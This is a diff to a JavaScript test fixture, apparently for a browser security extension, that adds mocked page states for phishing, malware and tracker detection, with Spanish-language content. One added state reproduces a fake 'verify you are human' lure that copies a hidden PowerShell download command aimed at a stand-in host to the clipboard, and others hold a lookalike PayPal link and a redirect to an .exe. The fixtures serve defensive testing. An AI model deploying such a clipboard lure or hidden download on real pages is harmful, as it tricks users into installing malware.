@@ -32,7 +32,13 @@ export const ESTADOS = {
     refrescos: ['0; url=https://archivos.com/factura.exe'],
   }),
   enlace: { estado: 'listo', tipo: 'enlace', resultado: analizarEnlace('https://paypa1-login.xyz/validar', datos, { texto: 'www.paypal.com' }) },
-  listado: pagina('https://cuenta-en-revision.com/acceso', {}, { lista: { fecha: '2026-12-04', contiene: () => true } }),
+  listado: pagina('https://cuenta-en-revision.com/acceso', {}, { lista: { fuentes: Object.fromEntries(['malware', 'phishing', 'amenazas'].map((id) => [id, { fecha: '2026-12-04', contiene: () => true }])) } }),
+  malware: pagina('https://visor-de-videos.com/ver', {
+    texto: 'Verifica que eres humano: no eres un robot. Presiona Windows + R, luego Ctrl + V y Enter.',
+    scripts: ['navigator.clipboard.writeText("powershell -w hidden -c iwr ejemplo.invalid")'],
+    recursos: [{ url: 'https://script.hotjar.com/', tipo: 'script' }, { url: 'https://anuncios-emergentes.com/', tipo: 'script' }],
+  }, { lista: { fuentes: { publicidad: { fecha: '2026-12-04', contiene: (n) => n === 'anuncios-emergentes.com' } } } }),
+  avisos: pagina('https://revista-de-ejemplo.com/', { recursos: [{ url: 'https://script.hotjar.com/', tipo: 'script' }, { url: 'https://www.clarity.ms/', tipo: 'script' }] }),
   bloqueado: pagina('https://cuenta-en-revision.com/acceso', {}, { consultas: { host: 'cuenta-en-revision.com', dominio: 'cuenta-en-revision.com', bloqueado: true, creado: new Date(Date.now() - 3 * 864e5).toISOString(), fallidas: [] } }),
   'sin-respuesta': pagina('https://www.ejemplo.com/', {}, { consultas: { host: 'www.ejemplo.com', dominio: 'ejemplo.com', bloqueado: false, creado: null, fallidas: ['la antigüedad del dominio'] } }),
   'sin-permiso': { estado: 'sin-permiso', tipo: 'pagina' },
@@ -51,7 +57,7 @@ function simulacion(nombre, automatico) {
     storage: {
       session: { get: async (k) => ({ [k]: ${estado} ?? undefined }), onChanged: { addListener() {} } },
       local: {
-        valores: { automatico: ${automatico}, consultas: ${automatico}, lista: ${automatico} ? { activa: true, cantidad: 392164, fecha: '2026-12-04T12:00:00Z' } : undefined },
+        valores: { automatico: ${automatico}, consultas: ${automatico}, lista: ${automatico} ? { activa: true, fuentes: { phishing: { cantidad: 392164, fecha: '2026-12-04T12:00:00Z' }, amenazas: { cantidad: 137609, fecha: '2026-12-04T15:00:00Z' } } } : undefined },
         get: async function (k) { return { [k]: this.valores[k] }; },
         set: async function (v) { Object.assign(this.valores, v); },
         onChanged: { addListener() {} },
